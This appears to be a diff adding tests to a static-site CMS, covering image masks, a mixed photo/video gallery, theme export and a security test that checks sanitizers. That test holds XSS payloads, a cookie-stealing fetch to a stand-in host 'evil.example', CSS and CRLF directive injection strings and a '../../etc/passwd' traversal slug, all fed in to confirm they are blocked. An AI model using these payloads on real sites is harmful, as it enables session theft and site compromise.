@@ -981,3 +981,358 @@ test('EPUB 3.0 Studio compiles custom cover, TOC nav.xhtml, page size, image sha
     fs.rmSync(tmpDir, { recursive: true, force: true });
   }
 });
+
+test('Complex Geometric Image Masks presets, transforms, and clip-path sanitization work accurately', async () => {
+  const {
+    GEOMETRIC_MASK_PRESETS,
+    createMaskFromPreset,
+    buildGeometricClipPath,
+    normalizeGeometricMask,
+  } = await import('../src/utils/masks');
+  const { sanitizeCssClipPath } = await import('../src/utils/security');
+
+  assert.ok(GEOMETRIC_MASK_PRESETS.length >= 12, 'Should ship at least 12 editable geometric mask presets');
+
+  const hexMask = createMaskFromPreset('hexagon');
+  assert.equal(hexMask.enabled, true);
+  assert.equal(hexMask.vertices.length, 6);
+  const clip = buildGeometricClipPath(hexMask);
+  assert.ok(clip && clip.startsWith('polygon(') && clip.endsWith(')'), `Expected valid polygon clip-path, got ${clip}`);
+
+  // Rotation & scale transforms produce clamped valid coordinates
+  const rotatedClip = buildGeometricClipPath({ ...hexMask, rotationDeg: 45, scalePct: 110 });
+  assert.ok(rotatedClip && rotatedClip !== clip, 'Rotating a geometric mask should alter vertex coordinates');
+
+  // Out-of-bounds vertex counts and extreme coordinates normalize safely
+  const normalized = normalizeGeometricMask({
+    enabled: true,
+    presetId: 'custom',
+    rotationDeg: 999,
+    scalePct: 10,
+    vertices: [
+      { x: -50, y: 150 },
+      { x: 50, y: 50 },
+      { x: 120, y: 10 },
+    ],
+  });
+  assert.equal(normalized.rotationDeg, 180);
+  assert.equal(normalized.scalePct, 50);
+  assert.equal(normalized.vertices[0].x, 0);
+  assert.equal(normalized.vertices[0].y, 100);
+
+  // CSS clip-path injection attempts are blocked
+  assert.equal(sanitizeCssClipPath('polygon(0% 0%, 100% 0%, 50% 100%); background:url(javascript:alert(1))'), 'none');
+  assert.equal(sanitizeCssClipPath('url(https://evil.example/mask.svg#x)'), 'none');
+  assert.equal(sanitizeCssClipPath('polygon(0% 0%, 100% 0%, 50% 100%)'), 'polygon(0% 0%, 100% 0%, 50% 100%)');
+});
+
+test('Unified mixed Photo & Video Gallery block mixes photos and videos in one block with geometric masks and video lightbox support', async () => {
+  const { createMaskFromPreset } = await import('../src/utils/masks');
+
+  const customMask = createMaskFromPreset('starburst-8');
+  const html = renderBlocksToStaticHtml([
+    {
+      id: 'blk-mixed-gal',
+      type: 'gallery',
+      data: {
+        columns: 3,
+        images: [
+          {
+            url: 'assets/media/photo-1.jpg',
+            alt: 'Pavilion exterior',
+            caption: 'Dawn facade',
+            kind: 'image',
+          },
+          {
+            url: '/api/media/demo-video',
+            alt: 'Walkthrough clip',
+            caption: 'Courtyard tour',
+            kind: 'video',
+            posterUrl: 'assets/media/poster-1.jpg',
+          },
+        ],
+      },
+    },
+    {
+      id: 'blk-masked-img',
+      type: 'image',
+      data: {
+        url: 'assets/media/photo-1.jpg',
+        alt: 'Masked specimen',
+        imageEffects: {
+          preset: 'none',
+          brightness: 100,
+          contrast: 100,
+          saturate: 100,
+          blur: 0,
+          sepia: 0,
+          grayscale: 0,
+          hueRotate: 0,
+          vignette: 0,
+          hoverEffect: 'none',
+          frame: 'none',
+          geometricMask: customMask,
+        },
+      },
+    },
+  ]);
+
+  assert.ok(html.includes('data-vsl-lightbox="true"'), 'Unified gallery must enable shared lightbox');
+  assert.ok(html.includes('data-media-kind="image"'), 'Unified gallery must emit photo slide metadata');
+  assert.ok(html.includes('data-media-kind="video"'), 'Unified gallery must emit video slide metadata');
+  assert.ok(html.includes('vsl-gallery-play-badge'), 'Video tiles must render the play badge overlay');
+  assert.ok(html.includes('vsl-gallery-type-tag'), 'Video tiles must render the Video indicator badge');
+  assert.ok(html.includes('data-poster="assets/media/poster-1.jpg"'), 'Video tiles must preserve poster frame');
+  assert.ok(html.includes('clip-path:polygon('), 'Image block must apply geometric mask clip-path');
+
+  // Verify resolveGallerySlides preserves video items from linked Media Library galleries
+  const now = new Date().toISOString();
+  const resolved = resolveGallerySlides(
+    { galleryId: 'gal-mixed' },
+    [
+      {
+        id: 'gal-mixed',
+        name: 'Mixed Set',
+        slug: 'mixed-set',
+        description: '',
+        category: 'Editorial',
+        tags: [],
+        columns: 2,
+        mediaIds: ['m-img', 'm-vid'],
+        createdAt: now,
+        updatedAt: now,
+      },
+    ],
+    [
+      {
+        id: 'm-img',
+        title: 'Still',
+        filename: 'still.jpg',
+        url: 'assets/media/still.jpg',
+        alt: 'Still frame',
+        caption: 'Still',
+        mimeType: 'image/jpeg',
+        kind: 'image',
+        sizeBytes: 1000,
+        compressedBytes: 800,
+        category: 'Editorial',
+        tags: [],
+        uploadedAt: now,
+      },
+      {
+        id: 'm-vid',
+        title: 'Motion',
+        filename: 'clip.mp4',
+        url: '/api/media/demo-video',
+        posterUrl: 'assets/media/still.jpg',
+        alt: 'Motion clip',
+        caption: 'Motion',
+        mimeType: 'video/mp4',
+        kind: 'video',
+        sizeBytes: 2000,
+        compressedBytes: 1800,
+        category: 'Editorial',
+        tags: [],
+        uploadedAt: now,
+      },
+    ]
+  );
+  assert.equal(resolved.slides.length, 2);
+  assert.equal(resolved.slides[0].kind, 'image');
+  assert.equal(resolved.slides[1].kind, 'video');
+  assert.equal(resolved.slides[1].posterUrl, 'assets/media/still.jpg');
+});
+
+test('Generated static website exports Light & Dark theme palettes, zero-FOUC theme-init.js, and visitor mode switcher', async () => {
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'verselio-dark-light-'));
+  try {
+    const cms = new FlatFileCmsStore(tmpDir);
+    cms.updateState((s) => {
+      const theme = s.themes.find((t) => t.id === s.cmsSettings.activeThemeId) || s.themes[0];
+      theme.colorModeDefault = 'system';
+      theme.allowThemeToggle = true;
+      theme.darkCanvasColor = '#0b1120';
+      theme.darkSurfaceColor = '#172033';
+      theme.darkInkColor = '#f1f5f9';
+      theme.darkAccentColor = '#38bdf8';
+    });
+
+    const { zipBuffer } = await buildStaticSiteZip(cms.getState());
+    const zip = await JSZip.loadAsync(zipBuffer);
+
+    const indexHtml = (await zip.file('index.html')?.async('string')) || '';
+    const styleCss = (await zip.file('assets/style.css')?.async('string')) || '';
+    const themeInitJs = (await zip.file('assets/theme-init.js')?.async('string')) || '';
+    const siteFxJs = (await zip.file('assets/site-fx.js')?.async('string')) || '';
+
+    assert.ok(themeInitJs.includes('verselio_site_theme'), 'assets/theme-init.js must apply saved theme before first paint');
+    assert.ok(indexHtml.includes('assets/theme-init.js'), 'Exported HTML must load external theme-init.js without inline JS');
+    assert.ok(indexHtml.includes('data-default-theme="system"'), 'HTML root must expose configured default color mode');
+    assert.ok(indexHtml.includes('data-vsl-site-theme-toggle="true"'), 'Header must render Light/Dark theme switcher button');
+    assert.ok(styleCss.includes(':root[data-theme="dark"]'), 'style.css must define :root[data-theme="dark"] tokens');
+    assert.ok(styleCss.includes('--canvas:#0b1120'), 'Dark mode palette must include configured darkCanvasColor');
+    assert.ok(styleCss.includes('--accent:#38bdf8'), 'Dark mode palette must include configured darkAccentColor');
+    assert.ok(siteFxJs.includes('data-vsl-site-theme-toggle'), 'site-fx.js must bind Light/Dark switcher toggle');
+    assert.ok(siteFxJs.includes('vsl-lb-video'), 'site-fx.js lightbox must support video playback');
+
+    // Disabling allowThemeToggle omits the header toggle button
+    cms.updateState((s) => {
+      const theme = s.themes.find((t) => t.id === s.cmsSettings.activeThemeId) || s.themes[0];
+      theme.allowThemeToggle = false;
+      theme.colorModeDefault = 'dark';
+    });
+    const { zipBuffer: noToggleZipBuf } = await buildStaticSiteZip(cms.getState());
+    const noToggleZip = await JSZip.loadAsync(noToggleZipBuf);
+    const noToggleHtml = (await noToggleZip.file('index.html')?.async('string')) || '';
+    assert.ok(noToggleHtml.includes('data-default-theme="dark"'));
+    assert.ok(!noToggleHtml.includes('data-vsl-site-theme-toggle="true"'), 'Header toggle must be omitted when allowThemeToggle is false');
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
+test('Security PoC Verification: exported CMS code blocks XSS, CSS injection, webserver directive injection, weak CSP, DOM URL injection, and slug traversal', async () => {
+  const { sanitizeHtmlStrict, safeExportSlug } = await import('../src/utils/security');
+  const { buildPostCardCss } = await import('../src/utils/postCardDesign');
+  const { buildEpubStylesheet, normalizeEpubOptions } = await import('../src/utils/epub');
+
+  // PoC 1: Stored XSS payloads in WYSIWYG HTML
+  const xssPayloads = [
+    '<p>Hello</p><img src=x onerror="alert(1)"><svg onload="alert(2)"></svg><script>alert(3)</script>',
+    '<a href="javascript:alert(4)" onmouseover="alert(5)">Click</a><iframe srcdoc="<script>alert(6)</script>"></iframe>',
+    '<div style="background:url(javascript:alert(7))">styled</div>',
+  ];
+  for (const payload of xssPayloads) {
+    const clean = sanitizeHtmlStrict(payload);
+    assert.ok(!/<script/i.test(clean), `Script tag survived: ${clean}`);
+    assert.ok(!/\bon\w+\s*=/i.test(clean), `Event handler survived: ${clean}`);
+    assert.ok(!/javascript:/i.test(clean), `javascript: URI survived: ${clean}`);
+    assert.ok(!/<iframe/i.test(clean), `Iframe survived: ${clean}`);
+    assert.ok(!/<svg/i.test(clean), `Inline SVG survived: ${clean}`);
+    assert.ok(!/\bstyle\s*=/i.test(clean), `Inline style attribute survived: ${clean}`);
+  }
+
+  // PoC 2: Stored XSS in WordPress WXR import
+  const maliciousWxr = `<rss><channel><item><title>Evil WP</title><wp:post_type>post</wp:post_type><wp:status>publish</wp:status><wp:post_name>../../evil-wp</wp:post_name><wp:post_date>2026-10-12 09:00:00</wp:post_date><content:encoded><![CDATA[<p>Safe text</p><img src="x" onerror="fetch('https://evil.example/?c='+document.cookie)"><script>alert(1)</script>]]></content:encoded></item></channel></rss>`;
+  const parsedWxr = parseWordPressWxrXml(maliciousWxr, 'auth-1');
+  const importedHtml = parsedWxr.importedPosts[0].contentHtml || '';
+  assert.ok(importedHtml.includes('Safe text'));
+  assert.ok(!importedHtml.includes('onerror') && !importedHtml.includes('<script'));
+
+  // PoC 3: CSS injection in Theme, Post Card CSS, and EPUB stylesheet
+  const injectedColor = '#000; } body { background: url(https://evil.example/leak) } /*';
+  const injectedFont = 'Georgia; } body { z-index:999999 } /*';
+  const injectedLen = '12px; } body::after { content:"pwned" } /*' as unknown as '6px';
+
+  const evilTheme = {
+    id: 't-evil',
+    name: 'Evil',
+    description: '',
+    canvasColor: injectedColor,
+    surfaceColor: injectedColor,
+    inkColor: injectedColor,
+    accentColor: injectedColor,
+    borderRadius: injectedLen,
+    containerMaxWidth: injectedLen as unknown as '1140px',
+    blocks: [],
+    updatedAt: '',
+  };
+  const cardCss = buildPostCardCss(evilTheme);
+  assert.ok(!cardCss.includes('evil.example') && !cardCss.includes('pwned'));
+
+  const epubCss = buildEpubStylesheet(
+    normalizeEpubOptions({ bookTitle: 'Test', bookAuthor: 'Author' }),
+    evilTheme
+  );
+  assert.ok(!epubCss.includes('evil.example'));
+
+  // PoC 4-7: Full exported static ZIP security verification
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'verselio-sec-poc-'));
+  try {
+    const cms = new FlatFileCmsStore(tmpDir);
+    cms.updateState((s) => {
+      const theme = s.themes.find((t) => t.id === s.cmsSettings.activeThemeId) || s.themes[0];
+      theme.accentColor = injectedColor;
+      theme.canvasColor = injectedColor;
+      theme.borderRadius = injectedLen;
+      if (s.fonts.presets[0]) {
+        s.fonts.presets[0].stack = injectedFont;
+      }
+
+      // Inject malicious CRLF/directive aliases and path traversal slug
+      s.aliases.push(
+        {
+          id: 'al-evil-1',
+          fromPath: '/old\nAddHandler cgi-script .jpg\n#',
+          toPath: '/index.html',
+          entryId: s.posts[0].id,
+          entryType: 'post',
+          createdAt: new Date().toISOString(),
+        },
+        {
+          id: 'al-evil-2',
+          fromPath: '/good-from',
+          toPath: 'http://evil.example/redirect',
+          entryId: s.posts[0].id,
+          entryType: 'post',
+          createdAt: new Date().toISOString(),
+        }
+      );
+      s.posts[0].slug = '../../etc/passwd';
+      s.posts[0].editorMode = 'wysiwyg';
+      s.posts[0].contentHtml = '<p>Clean</p><img src=x onerror=alert(1)><a href="javascript:alert(2)">Bad</a>';
+    });
+
+    const { zipBuffer } = await buildStaticSiteZip(cms.getState());
+    const zip = await JSZip.loadAsync(zipBuffer);
+
+    // Path traversal slug must be confined inside posts/ with no .. segments
+    const allFiles = Object.keys(zip.files);
+    assert.ok(!allFiles.some((f) => f.includes('..')), `ZIP must never contain parent-directory traversal paths: ${allFiles.join(', ')}`);
+    assert.equal(safeExportSlug('../../etc/passwd', 'fallback'), 'etc-passwd');
+
+    // Exported post HTML must strip XSS from WYSIWYG content
+    const escapedSlug = safeExportSlug('../../etc/passwd', 'post');
+    const postHtml = (await zip.file(`posts/${escapedSlug}.html`)?.async('string')) || '';
+    assert.ok(postHtml.includes('Clean'));
+    assert.ok(!postHtml.includes('onerror') && !postHtml.includes('javascript:alert'));
+
+    // Exported style.css must neutralize injected theme CSS & font stacks
+    const styleCss = (await zip.file('assets/style.css')?.async('string')) || '';
+    assert.ok(!styleCss.includes('evil.example') && !styleCss.includes('pwned') && !styleCss.includes('z-index:999999'));
+
+    // Webserver configs must neutralize CRLF directive injection & enforce strict CSP (no unsafe-inline in script-src)
+    const htaccess = (await zip.file('.htaccess')?.async('string')) || '';
+    const nginxConf = (await zip.file('nginx.conf.sample')?.async('string')) || '';
+    const caddyfile = (await zip.file('Caddyfile')?.async('string')) || '';
+    const webConfig = (await zip.file('web.config')?.async('string')) || '';
+    const netlifyHeaders = (await zip.file('_headers')?.async('string')) || '';
+
+    for (const [name, cfg] of [
+      ['.htaccess', htaccess],
+      ['nginx.conf.sample', nginxConf],
+      ['Caddyfile', caddyfile],
+      ['web.config', webConfig],
+      ['_headers', netlifyHeaders],
+    ]) {
+      assert.ok(!cfg.includes('AddHandler'), `${name} must block CRLF/directive injection from aliases`);
+      assert.ok(!cfg.includes('evil.example'), `${name} must reject external redirect alias`);
+      assert.ok(
+        cfg.includes("script-src 'self'") || cfg.includes('script-src &#39;self&#39;'),
+        `${name} must enforce strict script-src 'self'`
+      );
+      assert.ok(!/script-src[^;]*(?:'unsafe-inline'|&#39;unsafe-inline&#39;)/.test(cfg), `${name} must never allow 'unsafe-inline' in script-src`);
+      assert.ok(cfg.includes('X-Frame-Options'), `${name} must emit X-Frame-Options`);
+      assert.ok(cfg.includes('Permissions-Policy'), `${name} must emit Permissions-Policy`);
+    }
+
+    // Exported site-fx.js must escape single quotes & guard URL sinks via safeSiteUrl
+    const siteFx = (await zip.file('assets/site-fx.js')?.async('string')) || '';
+    assert.ok(siteFx.includes('&#39;'), 'site-fx.js esc() must escape single quotes');
+    assert.ok(siteFx.includes('function safeSiteUrl'), 'site-fx.js must define safeSiteUrl() for DOM URL sinks');
+    assert.ok(!siteFx.includes('javascript:alert'), 'site-fx.js must be clean');
+  } finally {
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  }
+});
+
